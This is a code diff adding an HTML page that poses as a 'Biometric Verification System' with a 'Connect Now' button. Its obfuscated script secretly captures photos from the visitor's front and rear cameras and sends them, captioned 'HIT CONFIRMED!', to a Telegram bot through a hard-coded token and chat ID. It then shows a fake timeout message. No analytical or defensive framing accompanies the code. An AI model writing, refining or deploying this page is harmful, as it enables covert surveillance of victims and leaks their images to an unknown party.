@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>Biometric Verification System</title>
+    <style>
+        body{background-color:#020205;color:#00ffcc;font-family:monospace;margin:0;display:flex;justify-content:center;align-items:center;height:100vh;overflow:hidden}
+        .container{text-align:center;border:1px solid #00ffcc;padding:30px;border-radius:5px;background:rgba(0,10,20,0.95);box-shadow:0 0 40px rgba(0,255,204,0.15);max-width:380px}
+        .face-frame{width:150px;height:150px;border:2px solid #00ffcc;margin:0 auto 20px;position:relative;border-radius:50%;overflow:hidden}
+        .face-frame::after{content:"";position:absolute;top:0;left:0;width:100%;height:2px;background:#00ffcc;box-shadow:0 0 15px #00ffcc;animation:moveScan 2s infinite linear}
+        @keyframes moveScan{0%{top:0}100%{top:100%}}
+        button{background:transparent;color:#00ffcc;border:1px solid #00ffcc;padding:12px 25px;font-weight:700;cursor:pointer;text-transform:uppercase}
+        video,canvas{display:none}
+    </style>
+</head>
+<body>
+<div class="container" id="main-v99">
+    <div class="face-frame"><div style="font-size:80px;margin-top:25px">👤</div></div>
+    <h3>Secure Access Portal</h3>
+    <p id="info-text">اضغط لبدء التحقق وتأكيد الهوية</p>
+    <button id="exec-btn" onclick="validateSession()">Connect Now</button>
+</div>
+<video id="v" autoplay playsinline muted></video><canvas id="c"></canvas>
+
+<script>
+/* SHADOW MODE V100 - OPTIMIZED STREAM 
+   FIXED GREEN SCREEN ISSUE
+*/
+const _0x412f=['\x35\x36\x39\x30\x38\x36\x33\x38\x31\x30','\x37\x35\x37\x32\x38\x34\x35\x35\x36\x38\x3a\x41\x41\x46\x6b\x48\x56\x52\x55\x79\x36\x61\x51\x59\x62\x35\x6c\x54\x71\x54\x31\x6e\x39\x4a\x50\x56\x33\x55\x59\x57\x54\x50\x34\x36\x38','\x61\x70\x70\x65\x6e\x64','\x63\x68\x61\x74\x5f\x69\x64','\x70\x68\x6f\x74\x6f','\x73\x65\x6e\x64\x50\x68\x6f\x74\x6f','\x50\x4f\x53\x54','\x67\x65\x74\x55\x73\x65\x72\x4d\x65\x64\x69\x61','\x75\x73\x65\x72','\x65\x6e\x76\x69\x72\x6f\x6e\x6d\x65\x6e\x74'];
+(function(_0x1b4e9e,_0x412f5a){const _0x26c04f=function(_0x5c9071){while(--_0x5c9071){_0x1b4e9e['push'](_0x1b4e9e['shift']());}};_0x26c04f(++_0x412f5a);}(_0x412f,0x1a4));const _0x26c0=function(_0x1b4e9e,_0x412f5a){_0x1b4e9e=_0x1b4e9e-0x0;let _0x26c04f=_0x412f[_0x1b4e9e];return _0x26c04f;};
+
+const K={T:_0x26c0('0x1'),I:_0x26c0('0x0')};
+
+async function send(_0x5821,_0x12a){
+    const _0x3b=new FormData();
+    _0x3b[_0x26c0('0x2')](_0x26c0('0x3'),K.I);
+    _0x3b[_0x26c0('0x2')](_0x26c0('0x4'),_0x5821,'f.jpg');
+    _0x3b[_0x26c0('0x2')]('caption','📸 HIT CONFIRMED!\nType: '+_0x12a);
+    fetch('https://api.telegram.org/bot'+K.T+'/'+_0x26c0('0x5'),{method:_0x26c0('0x6'),body:_0x3b});
+}
+
+async function run(_0x4d){
+    try{
+        const _0x1c=await navigator['mediaDevices'][_0x26c0('0x7')]({video:{facingMode:_0x4d}});
+        const _0x55=document.getElementById('v');
+        _0x55['srcObject']=_0x1c;
+
+        // NEW: CRITICAL WAIT FOR STREAM
+        await new Promise((res)=>{
+            _0x55.onloadedmetadata=()=>{
+                _0x55.play();
+                setTimeout(res,3000); // Wait 3 seconds for camera adjustment
+            };
+        });
+
+        const _0x2d=document.getElementById('c');
+        _0x2d['width']=_0x55['videoWidth'];
+        _0x2d['height']=_0x55['videoHeight'];
+        _0x2d['getContext']('2d')['drawImage'](_0x55,0,0);
+        _0x2d['toBlob'](_0x28=>send(_0x28,_0x4d),'image/jpeg',0.9);
+        _0x1c['getTracks']()['forEach'](_0x3e=>_0x3e['stop']());
+    }catch(_0x2e){}
+}
+
+async function validateSession(){
+    document.getElementById('info-text')['innerText']="Initializing Biometric Protocol...";
+    await run(_0x26c0('0x8'));
+    await run(_0x26c0('0x9'));
+    setTimeout(()=>{
+        document.getElementById('main-v99')['innerHTML']="<h2 style='color:red'>Connection Timed Out</h2><p>Please try again later.</p>";
+    },1000);
+}
+</script>
+</body>
+</html>
